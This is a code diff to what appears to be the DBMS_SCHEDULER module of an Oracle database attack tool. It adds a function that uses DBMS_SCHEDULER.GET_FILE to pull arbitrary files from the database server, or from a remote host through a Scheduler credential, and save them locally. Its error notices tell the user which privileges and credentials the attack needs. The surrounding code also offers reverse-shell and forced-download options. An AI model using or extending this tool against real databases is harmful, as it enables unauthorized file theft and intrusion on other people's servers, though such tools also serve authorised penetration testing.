@@ -2,7 +2,7 @@
 # -*- coding: utf-8 -*-
 
 from OracleDatabase import OracleDatabase
-import logging, subprocess
+import logging, subprocess, oracledb
 from Utils import ErrorSQLRequest, checkOptionsGivenByTheUser
 from Constants import *
 from time import sleep
@@ -240,6 +240,50 @@ class DbmsScheduler (OracleDatabase):
 		self.__removeJob__(self.jobName, force=False, defer=True)
 		return status
 
+	def getFile(self, remotePath, localPath, sourceHost=None, credential=None):
+		'''
+		Download a remote file into localPath using DBMS_SCHEDULER.GET_FILE. The bytes come back over
+		the connection as a BLOB, so it is binary-safe (no UTL_FILE line-length / DBMS_OUTPUT limits:
+		a clean alternative to the legacy utlfile/dbmslob --getFile). No OS command is executed.
+		source_host/credential left NULL => the database server's own filesystem; give both to read
+		from a remote host through a Scheduler agent + credential. Needs the CREATE EXTERNAL JOB
+		privilege. Returns True on success, else False/Exception.
+		'''
+		cursor = self.args['dbcon'].cursor()
+		data = None
+		try:
+			# Real 11g+ signature: GET_FILE(source_file, source_host, credential_name, file_contents IN/OUT).
+			# All are mandatory; passing a BLOB file_contents selects the binary overload (there is also a
+			# CLOB one). file_contents is IN/OUT and must be a non-NULL (empty) LOB on input: GET_FILE fills
+			# it, then we read it back. A Scheduler credential is required (see --sched-credential).
+			templob = self.args['dbcon'].createlob(oracledb.DB_TYPE_BLOB)
+			parameters = {'source_file': remotePath, 'source_host': sourceHost, 'credential_name': credential, 'file_contents': templob}
+			cursor.callproc(name="DBMS_SCHEDULER.get_file", keywordParameters=parameters)
+			data = templob.read()
+		except Exception as e:
+			logging.info("Impossible to get the file `{0}` with DBMS_SCHEDULER.get_file: {1}".format(remotePath, self.cleanError(e)))
+			self.args['print'].badNews("Impossible to get the file `{0}`: {1}".format(remotePath, self.cleanError(e)))
+			if "ORA-27451" in str(e):
+				self.args['print'].printImportantNotice("DBMS_SCHEDULER.get_file requires a Scheduler credential (a non-NULL credential_name, observed on 11.1 -> 21c). Create one and pass it with --sched-credential, e.g.: exec DBMS_CREDENTIAL.CREATE_CREDENTIAL('ODATCRED','<os_user>','<os_password>'); (on 11g: DBMS_SCHEDULER.CREATE_CREDENTIAL). The OS account must be able to read the target file.")
+			elif "ORA-27369" in str(e):
+				self.args['print'].printImportantNotice("The Scheduler ran but the file transfer job failed (ORA-27369). Usually the credential's OS account is wrong or cannot read the file, or external jobs are not configured on the host. Check --sched-credential (right OS user/password with read access) and the external-job agent/extjob setup.")
+			elif "ORA-27486" in str(e) or "ORA-01031" in str(e) or "privile" in str(e).lower():
+				self.args['print'].printImportantNotice("DBMS_SCHEDULER.get_file needs the CREATE EXTERNAL JOB privilege: 'GRANT CREATE EXTERNAL JOB TO {0}' (a privileged user).".format(self.args['user'].upper()))
+			cursor.close()
+			return ErrorSQLRequest(e)
+		cursor.close()
+		if isinstance(data, str):
+			data = data.encode('latin-1', 'backslashreplace')
+		try:
+			localFile = open(localPath, 'wb')
+			localFile.write(data if data else b'')
+			localFile.close()
+		except Exception as e:
+			self.args['print'].badNews("Got the file but impossible to write it locally to `{0}`: {1}".format(localPath, str(e)))
+			return False
+		self.args['print'].goodNews("Downloaded `{0}` ({1} bytes) from the {2} server to `{3}` (DBMS_SCHEDULER.get_file)".format(remotePath, len(data) if data else 0, self.args['server'], localPath))
+		return True
+
 	def testAll (self):
 		'''
 		Test all functions
@@ -260,7 +304,7 @@ def runDbmsSchedulerModule(args):
 	Run the DBMSAdvisor module
 	'''
 	status = True
-	if checkOptionsGivenByTheUser(args,["test-module","exec","reverse-shell","make-download"]) == False : return EXIT_MISS_ARGUMENT
+	if checkOptionsGivenByTheUser(args,["test-module","exec","reverse-shell","make-download","get-file"]) == False : return EXIT_MISS_ARGUMENT
 	dbmsScheduler = DbmsScheduler(args)
 	status = dbmsScheduler.connection(stopIfError=True)
 	if args['test-module'] == True :
@@ -285,6 +329,10 @@ def runDbmsSchedulerModule(args):
 		args['print'].title("Try to make the target {0} download local file {1} with powershell over http, and saved it in {2}".format(args['server'], args['make-download'][0], args['make-download'][1]))
 		args['print'].printImportantNotice("You have to serve the file according to your path {0} over a http server. 'python -m SimpleHTTPServer PORT' can be used for example ".format(args['make-download'][0]))
 		dbmsScheduler.makeDownloadFile(urlToFile=args['make-download'][0], remoteFilePath=args['make-download'][1])
+	# Option 3: download a remote file with DBMS_SCHEDULER.get_file (binary-safe BLOB, no OS command)
+	if args['get-file'] != None:
+		args['print'].title("Download `{0}` from the {1} server to `{2}` (DBMS_SCHEDULER.get_file)".format(args['get-file'][0],args['server'],args['get-file'][1]))
+		status = dbmsScheduler.getFile(remotePath=args['get-file'][0], localPath=args['get-file'][1], sourceHost=args['source-host'], credential=args['sched-credential'])
 	dbmsScheduler.close()
 
 
